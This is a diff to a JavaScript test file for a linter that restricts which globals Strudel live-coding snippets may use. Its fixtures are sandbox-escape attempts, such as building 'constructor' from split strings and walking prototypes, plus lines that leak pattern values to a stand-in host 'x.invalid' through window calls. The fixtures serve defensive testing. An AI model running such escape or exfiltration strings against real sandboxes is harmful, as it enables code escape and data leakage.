@@ -105,18 +105,27 @@ describe("strict: the names code may read from outside itself", () => {
       'const O = parseFractional("con" + "structor")\n$: s("bd")',
       'const k = "con"\nconst O = fractionalArgs(x => x)(k + "structor")\n$: s("bd")',
       'const O = squeeze\nconst F = O.getOwnPropertyDescriptor(O.getPrototypeOf(id), "x").value\n$: s("bd")',
-      // Window globals no list named.
-      '$: s("bd").fmap(v => open("http://x.invalid/?" + v) && v)',
+      // Window globals no list named. (`open` and `close` are Strudel's own signals on Strudel main: evalScope
+      // puts them on globalThis, so in the page they no longer reach `window.open`; `prompt` stands in.)
+      '$: s("bd").fmap(v => prompt("http://x.invalid/?" + v) && v)',
       '$: s("bd").fmap(v => opener && v)',
       '$: s("bd").fmap(v => alert(v))',
       '$: s("bd").fmap(v => history.back() && v)',
       '$: s("bd").fmap(v => getAudioContext().audioWorklet.addModule("data:text/javascript,1") && v)',
       // A local binding in one arrow does not make the name safe elsewhere.
-      '(open => open)(1)\n$: s("bd").fmap(v => open("http://x.invalid/") && v)',
+      '(prompt => prompt)(1)\n$: s("bd").fmap(v => prompt("http://x.invalid/") && v)',
       // Strudel's own doors: a clock, the realm's registries, bytebeat compiling a string.
       'const c = getTime()\n$: s("bd")',
       '$: s("bd").bbexpr("t*(t>>5)")',
       'const r = voicingRegistry\n$: s("bd")',
+      // New on Strudel main: the clock and the output hook, the realm-wide default join, bytebeat's short alias.
+      'const c = getClockTime()\n$: s("bd")',
+      'const f = getScheduleFunc()\n$: s("bd")',
+      'const g = getSchedule\n$: s("bd")',
+      'setScheduleFunc(x => x)\n$: s("bd")',
+      'setClockTime(() => 0)\n$: s("bd")',
+      'setDefaultJoin("mix")\n$: s("bd")',
+      '$: s("bd").bb("t*(t>>5)")',
     ]) {
       expect([code, ids(lintStrict(code))]).toEqual([code, expect.arrayContaining([DOM])]);
       const card = lintOak(code, { ...CARD, unlocked: new Set() }, []);
